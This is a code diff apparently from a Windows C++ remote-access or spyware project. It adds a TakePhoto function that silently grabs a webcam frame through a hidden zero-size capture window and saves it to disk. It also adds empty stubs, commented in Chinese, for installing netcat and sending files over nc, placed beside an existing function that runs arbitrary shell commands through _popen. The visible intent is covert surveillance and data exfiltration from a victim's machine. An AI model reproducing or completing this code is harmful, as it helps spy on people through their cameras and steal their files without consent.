@@ -21,6 +21,34 @@
 	return "";
 }*/
 
+
+
+int TakePhoto() {
+	HWND hwnd = capCreateCaptureWindow(L"Camera",
+		WS_CHILD,0,0,0,0,GetDesktopWindow(),0);
+	if (capDriverConnect(hwnd, 0)) {
+		Sleep(1000); // 等待摄像头初始化
+		capGrabFrame(hwnd);
+		capFileSaveDIB(hwnd, L"photo.bmp");
+		capDriverDisconnect(hwnd);
+	}
+	else {
+		std::cout << "Failed to connect to camera." << std::endl;
+		return -1;
+	}
+	return 0;
+}
+
+// netcat安装
+int nc_Install() {
+	// system();
+}
+
+// nc传输文件实现
+bool Send_File(const std::string& filePath) {
+	
+}
+
 std::string CommandRun(const std::string& command) {
 	FILE* pipe = _popen(command.c_str(), "r");
 	if (pipe == nullptr) {
